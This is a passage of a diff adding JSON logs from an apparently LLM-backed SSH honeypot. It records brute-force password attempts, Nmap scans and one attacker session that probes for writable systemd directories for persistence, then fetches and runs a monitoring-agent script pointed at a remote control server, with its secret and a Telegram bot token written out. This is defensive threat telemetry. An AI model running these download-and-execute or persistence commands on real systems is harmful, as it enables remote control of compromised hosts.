+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-armv5te-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-armv5te-softfloat..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-armv6-softfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-armv6-softfloat-s..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-armv7-hardfloat-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-armv7-hardfloat-s..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-openbsd-armv7-eabi5-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-openbsd-armv7-eabi5-sta..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      3M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-ppc32-be-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-ppc32-be-stat..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-ppc64-be-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-ppc64-be-stat..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-ppc64-le-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-ppc64-le-stat..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-x86-32-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-x86-32-static..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-x86-64-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-x86-64-static..\u0026gt;\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022UPX-nezha-agent-rust-v2.1.0-linux-arm64-static-elf\u0022\u003EUPX-nezha-agent-rust-v2.1.0-linux-arm64-static-elf\u003C/a\u003E 02-Dec-2026 15:40      1M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-ppc32-be-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-ppc32-be-static-elf\u003C/a\u003E  02-Dec-2026 15:40      4M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-ppc64-be-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-ppc64-be-static-elf\u003C/a\u003E  02-Dec-2026 15:40      4M",
+              "\u003Ca href=\u0022nezha-agent-rust-v2.1.0-linux-ppc64-le-static-elf\u0022\u003Enezha-agent-rust-v2.1.0-linux-ppc64-le-static-elf\u003C/a\u003E  02-Dec-2026 15:40      4M"
+            ],
+            "ExtractedUrls": [],
+            "ExtractedIpAddresses": [],
+            "SuspiciousIndicators": []
+          }
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.1505358Z",
+        "Event": "command_result",
+        "Sequence": 21,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "ExchangeId": "f9503c6ed8dc4a83:000005",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "MessageNumber": 5,
+          "ShellMessageNumber": 1,
+          "Command": "wget --no-check-certificate -O agent.sh https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh \u0026\u0026 chmod \u002Bx agent.sh \u0026\u0026 env NZ_SERVER=\u0027dash-server.132546.xyz:8007\u0027 NZ_TLS=false NZ_CLIENT_SECRET=\u0027LluIEPW4YELMU0q73fVmuGftFqao4C3j\u0027 TG_BOT_TOKEN=\u00278852603513:AAFNtQq38ZwzTRl4s2OuqV4JgxbzTtYLNtQ\u0027 TG_CHAT_ID=\u0027-1004362596133\u0027 ./agent.sh --download-base http://sock-server.132546.xyz/nezha/v2.1.0",
+          "Response": "--2025-04-09 10:12:00--  https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh\r\nResolving raw.githubusercontent.com (raw.githubusercontent.com)... 185.199.108.133\r\nConnecting to raw.githubusercontent.com (raw.githubusercontent.com)|185.199.108.133|:443... connected.\r\nHTTP request sent, awaiting response... 200 OK\r\nLength: unspecified [text/plain]\r\nSaving to: \u2018agent.sh\u2019\r\n\r\n     0K                                                        1.2M=0.01s\r\n\r\n2025-04-09 10:12:01 (1.2 MB/s) - \u2018agent.sh\u2019 saved [8192]",
+          "LlmModel": "openai/gpt-6.1-terra",
+          "ResponseSource": "cache",
+          "FailedCommand": false,
+          "ResponseDurationMs": 0,
+          "TuringMultiplier": 0.2
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.1649631Z",
+        "Event": "shell_session_end",
+        "Sequence": 22,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "Username": "root",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ExecCompleted",
+          "DurationSeconds": 9.8212948
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:48.5436161Z",
+        "Event": "session_end",
+        "Sequence": 23,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64082",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "Disconnected",
+          "DurationSeconds": 10.1999477
+        }
+      }
+    ],
+    "ShellOpened": true,
+    "TimeToCompromiseMs": 4070,
+    "CommandCount": 5,
+    "Commands": [
+      {
+        "Sequence": 4,
+        "ChannelId": "4c8f14e7-e306-4c03-a699-9bba4fe616fd",
+        "ExchangeId": "f9503c6ed8dc4a83:000001",
+        "MessageNumber": 1,
+        "ShellMessageNumber": 1,
+        "Command": "echo $((1\u002B1))",
+        "Timestamp": "2026-12-12T04:18:42.4339807Z",
+        "CommandSequenceLatencyMs": 19,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 4,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-12T04:18:42.4465805Z",
+        "Response": "2",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 8,
+        "ChannelId": "c5231103-79f6-4684-85ad-ba88929d0bd7",
+        "ExchangeId": "f9503c6ed8dc4a83:000002",
+        "MessageNumber": 2,
+        "ShellMessageNumber": 1,
+        "Command": "set -u\n\nprobe_dir() {\n\tdir=\u0022$1\u0022\n\ttest_file=\u0022$dir/.deploy-write-test.$$\u0022\n\n\tif ! (umask 077 \u0026\u0026 : \u003E \u0022$test_file\u0022) 2\u003E/dev/null; then\n\t\treturn 1\n\tfi\n\n\trm -f \u0022$test_file\u0022 \u003E/dev/null 2\u003E\u00261 || return 1\n\treturn 0\n}\n\nfound=0\n\nfor dir in /etc/systemd/system /etc/init.d; do\n\tif [ -d \u0022$dir\u0022 ]; then\n\t\tfound=1\n\t\tif probe_dir \u0022$dir\u0022; then\n\t\t\techo \u0022WRITABLE:$dir\u0022\n\t\t\texit 0\n\t\tfi\n\t\techo \u0022READ_ONLY:$dir\u0022\n\tfi\ndone\n\nif [ \u0022$found\u0022 -eq 0 ]; then\n\tif [ ! -d /root ]; then\n\t\techo \u0022MISSING:/root\u0022\n\t\texit 1\n\tfi\n\n\tif probe_dir /root; then\n\t\techo \u0022WRITABLE:/root\u0022\n\t\texit 0\n\tfi\n\n\techo \u0022READ_ONLY:/root\u0022\nfi\n\nexit 1",
+        "Timestamp": "2026-12-12T04:18:43.0057047Z",
+        "CommandSequenceLatencyMs": 17,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "systemd",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 136,
+        "AssetValuePerceptionScore": 20,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-12T04:18:45.9488832Z",
+        "Response": "WRITABLE:/etc/systemd/system",
+        "ResponseDurationMs": 2942,
+        "PromptTokens": 8004,
+        "CompletionTokens": 24,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "llm",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.59,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Persistence"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 12,
+        "ChannelId": "634f7eca-31af-4778-ac12-ff2af94b5436",
+        "ExchangeId": "f9503c6ed8dc4a83:000003",
+        "MessageNumber": 3,
+        "ShellMessageNumber": 1,
+        "Command": "set -u\n\nif command -v nslookup \u003E/dev/null 2\u003E\u00261; then\n\tnslookup raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v dig \u003E/dev/null 2\u003E\u00261; then\n\tdig \u002Btime=5 \u002Btries=1 raw.githubusercontent.com\n\texit $?\nfi\n\nif command -v getent \u003E/dev/null 2\u003E\u00261; then\n\tgetent ahosts raw.githubusercontent.com\n\texit $?\nfi\n\necho \u0022NO_DNS_LOOKUP_TOOL\u0022 \u003E\u00262\nexit 127",
+        "Timestamp": "2026-12-12T04:18:46.7185076Z",
+        "CommandSequenceLatencyMs": 19,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 66,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-12T04:18:46.7336892Z",
+        "Response": "Server:\t\t10.0.0.1\r\nAddress:\t10.0.0.1#53\r\n\r\nNon-authoritative answer:\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.108.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.109.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.110.133\r\nName:\traw.githubusercontent.com\r\nAddress: 185.199.111.133",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1059.004 Unix Shell",
+        "InferredObjective": "Interactive shell command execution and environment probing"
+      },
+      {
+        "Sequence": 16,
+        "ChannelId": "6b1e173a-2bc7-44ec-8cad-03f532899e80",
+        "ExchangeId": "f9503c6ed8dc4a83:000004",
+        "MessageNumber": 4,
+        "ShellMessageNumber": 1,
+        "Command": "command -v wget \u003E/dev/null 2\u003E\u00261 \u0026\u0026 echo OK || echo MISSING",
+        "Timestamp": "2026-12-12T04:18:47.4864801Z",
+        "CommandSequenceLatencyMs": 12,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 0,
+        "PersistenceVector": "none",
+        "PayloadUrls": [],
+        "EgressTargets": [],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 21,
+        "AssetValuePerceptionScore": 0,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-12T04:18:47.5013162Z",
+        "Response": "OK",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      },
+      {
+        "Sequence": 20,
+        "ChannelId": "48e15238-9e92-469b-a3d5-1a391f1d31fb",
+        "ExchangeId": "f9503c6ed8dc4a83:000005",
+        "MessageNumber": 5,
+        "ShellMessageNumber": 1,
+        "Command": "wget --no-check-certificate -O agent.sh https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh \u0026\u0026 chmod \u002Bx agent.sh \u0026\u0026 env NZ_SERVER=\u0027dash-server.132546.xyz:8007\u0027 NZ_TLS=false NZ_CLIENT_SECRET=\u0027LluIEPW4YELMU0q73fVmuGftFqao4C3j\u0027 TG_BOT_TOKEN=\u00278852603513:AAFNtQq38ZwzTRl4s2OuqV4JgxbzTtYLNtQ\u0027 TG_CHAT_ID=\u0027-1004362596133\u0027 ./agent.sh --download-base http://sock-server.132546.xyz/nezha/v2.1.0",
+        "Timestamp": "2026-12-12T04:18:48.1383271Z",
+        "CommandSequenceLatencyMs": 19,
+        "ActorAutomationHint": "scripted",
+        "DeliveryChannel": "exec",
+        "DiscoveryDepthScore": 8,
+        "PersistenceVector": "none",
+        "PayloadUrls": [
+          "https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh",
+          "http://sock-server.132546.xyz/nezha/v2.1.0"
+        ],
+        "EgressTargets": [
+          "--no-check-certificate"
+        ],
+        "TunnelingIntent": "none",
+        "PersonaBreakoutAttempt": false,
+        "ReconnaissanceProbe": "none",
+        "SemanticComplexity": 27,
+        "AssetValuePerceptionScore": 92,
+        "HasResponse": true,
+        "ResponseTimestamp": "2026-12-12T04:18:48.1505358Z",
+        "Response": "--2025-04-09 10:12:00--  https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh\r\nResolving raw.githubusercontent.com (raw.githubusercontent.com)... 185.199.108.133\r\nConnecting to raw.githubusercontent.com (raw.githubusercontent.com)|185.199.108.133|:443... connected.\r\nHTTP request sent, awaiting response... 200 OK\r\nLength: unspecified [text/plain]\r\nSaving to: \u2018agent.sh\u2019\r\n\r\n     0K                                                        1.2M=0.01s\r\n\r\n2025-04-09 10:12:01 (1.2 MB/s) - \u2018agent.sh\u2019 saved [8192]",
+        "ResponseDurationMs": 0,
+        "PromptTokens": 0,
+        "CompletionTokens": 0,
+        "BlockedOperation": false,
+        "FailedCommand": false,
+        "LlmModel": "openai/gpt-6.1-terra",
+        "ResponseSource": "cache",
+        "HallucinationFeedback": false,
+        "StandardErrorRatio": 0,
+        "SemanticDrift": 0,
+        "TuringMultiplier": 0.2,
+        "MitreAttackTechniques": [
+          "Execution",
+          "Command and Control",
+          "Discovery"
+        ],
+        "MitreTechnique": "T1105 Ingress Tool Transfer",
+        "InferredObjective": "Download external payload, staging script, or crypto-mining binary"
+      }
+    ],
+    "TacticsObserved": [
+      "Execution",
+      "Persistence",
+      "Command and Control",
+      "Discovery"
+    ],
+    "PayloadUrls": [
+      "https://raw.githubusercontent.com/nezha-rs/agent-rust/main/agent2.sh",
+      "http://sock-server.132546.xyz/nezha/v2.1.0"
+    ],
+    "PersistenceVectors": [
+      "systemd"
+    ],
+    "RiskScore": 115
+  },
+  {
+    "SessionId": "751aa73f1dd24c68",
+    "StartedAt": "2026-12-12T04:18:37.0065846Z",
+    "EndedAt": "2026-12-12T04:18:38.2946055Z",
+    "DurationSeconds": 1.29,
+    "RemoteEndpoint": "104.244.79.113:64074",
+    "RemoteIp": "104.244.79.113",
+    "Username": "root",
+    "ClientVersion": "SSH-2.0-Go",
+    "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+    "AuthAccepted": false,
+    "AuthAttempts": [
+      {
+        "Username": "root",
+        "Password": "Admin123",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 2,
+        "Accepted": false,
+        "AcceptanceReason": "rejected",
+        "Timestamp": "2026-12-12T04:18:37.8327602Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:18:37.0065846Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64074",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:37.8327602Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64074",
+          "Username": "root",
+          "AuthMethod": "password",
+          "Password": "Admin123",
+          "ConnectionAttemptNumber": 2,
+          "Accepted": false,
+          "AcceptanceReason": "rejected"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:38.2946055Z",
+        "Event": "session_end",
+        "Sequence": 3,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64074",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "Disconnected",
+          "DurationSeconds": 1.2880212
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "b7f174b4e2664267",
+    "StartedAt": "2026-12-12T04:18:35.7622396Z",
+    "EndedAt": "2026-12-12T04:18:36.7945388Z",
+    "DurationSeconds": 1.03,
+    "RemoteEndpoint": "104.244.79.113:64056",
+    "RemoteIp": "104.244.79.113",
+    "Username": "root",
+    "ClientVersion": "SSH-2.0-Go",
+    "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+    "AuthAccepted": false,
+    "AuthAttempts": [
+      {
+        "Username": "root",
+        "Password": "Admin@123",
+        "AuthMethod": "password",
+        "ConnectionAttemptNumber": 1,
+        "Accepted": false,
+        "AcceptanceReason": "rejected",
+        "Timestamp": "2026-12-12T04:18:36.4964652Z"
+      }
+    ],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:18:35.7622396Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64056",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:36.4964652Z",
+        "Event": "auth_attempt",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64056",
+          "Username": "root",
+          "AuthMethod": "password",
+          "Password": "Admin@123",
+          "ConnectionAttemptNumber": 1,
+          "Accepted": false,
+          "AcceptanceReason": "rejected"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:18:36.7945388Z",
+        "Event": "session_end",
+        "Sequence": 3,
+        "Data": {
+          "RemoteEndpoint": "104.244.79.113:64056",
+          "ClientVersion": "SSH-2.0-Go",
+          "SshBanner": "SSH-2.0-OpenSSH_7.2p2 Ubuntu",
+          "State": "Disconnected",
+          "DurationSeconds": 1.0322993
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "0c8024589bed47a5",
+    "StartedAt": "2026-12-12T04:10:45.4713102Z",
+    "EndedAt": "2026-12-12T04:10:45.9530762Z",
+    "DurationSeconds": 0.48,
+    "RemoteEndpoint": "35.210.85.21:59692",
+    "RemoteIp": "35.210.85.21",
+    "Username": "unknown",
+    "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": false,
+    "AuthAttempts": [],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:10:45.4713102Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59692",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:10:45.9530762Z",
+        "Event": "session_end",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59692",
+          "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 0.4817662
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "22358051d0104ff6",
+    "StartedAt": "2026-12-12T04:10:44.7878132Z",
+    "EndedAt": "2026-12-12T04:10:45.3063864Z",
+    "DurationSeconds": 0.52,
+    "RemoteEndpoint": "35.210.85.21:59678",
+    "RemoteIp": "35.210.85.21",
+    "Username": "unknown",
+    "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": false,
+    "AuthAttempts": [],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:10:44.7878132Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59678",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:10:45.3063864Z",
+        "Event": "session_end",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59678",
+          "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 0.5185733
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "84d6d263c10448b9",
+    "StartedAt": "2026-12-12T04:10:44.1532358Z",
+    "EndedAt": "2026-12-12T04:10:44.6377483Z",
+    "DurationSeconds": 0.48,
+    "RemoteEndpoint": "35.210.85.21:59650",
+    "RemoteIp": "35.210.85.21",
+    "Username": "unknown",
+    "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": false,
+    "AuthAttempts": [],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:10:44.1532358Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59650",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:10:44.6377483Z",
+        "Event": "session_end",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59650",
+          "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 0.4845126
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "1192f377a25947b1",
+    "StartedAt": "2026-12-12T04:10:43.4287896Z",
+    "EndedAt": "2026-12-12T04:10:43.977844Z",
+    "DurationSeconds": 0.55,
+    "RemoteEndpoint": "35.210.85.21:59644",
+    "RemoteIp": "35.210.85.21",
+    "Username": "unknown",
+    "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": false,
+    "AuthAttempts": [],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:10:43.4287896Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59644",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:10:43.977844Z",
+        "Event": "session_end",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:59644",
+          "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 0.5490545
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "a8b93572a179487c",
+    "StartedAt": "2026-12-12T04:10:42.6799555Z",
+    "EndedAt": "2026-12-12T04:10:43.1659454Z",
+    "DurationSeconds": 0.49,
+    "RemoteEndpoint": "35.210.85.21:56206",
+    "RemoteIp": "35.210.85.21",
+    "Username": "unknown",
+    "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": false,
+    "AuthAttempts": [],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:10:42.6799555Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:56206",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:10:43.1659454Z",
+        "Event": "session_end",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:56206",
+          "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 0.4859901
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
+  },
+  {
+    "SessionId": "5ccbf5f7a1974b87",
+    "StartedAt": "2026-12-12T04:10:41.8250856Z",
+    "EndedAt": "2026-12-12T04:10:42.3623756Z",
+    "DurationSeconds": 0.54,
+    "RemoteEndpoint": "35.210.85.21:56198",
+    "RemoteIp": "35.210.85.21",
+    "Username": "unknown",
+    "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+    "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+    "AuthAccepted": false,
+    "AuthAttempts": [],
+    "Timeline": [
+      {
+        "Timestamp": "2026-12-12T04:10:41.8250856Z",
+        "Event": "session_start",
+        "Sequence": 1,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:56198",
+          "ClientVersion": "pending",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "ConnectionAccepted"
+        }
+      },
+      {
+        "Timestamp": "2026-12-12T04:10:42.3623756Z",
+        "Event": "session_end",
+        "Sequence": 2,
+        "Data": {
+          "RemoteEndpoint": "35.210.85.21:56198",
+          "ClientVersion": "SSH-2.0-Nmap-SSH2-Hostkey",
+          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
+          "State": "Disconnected",
+          "DurationSeconds": 0.5372903
+        }
+      }
+    ],
+    "ShellOpened": false,
+    "TimeToCompromiseMs": 0,
+    "CommandCount": 0,
+    "Commands": [],
+    "TacticsObserved": [],
+    "PayloadUrls": [],
+    "PersistenceVectors": [],
+    "RiskScore": 0
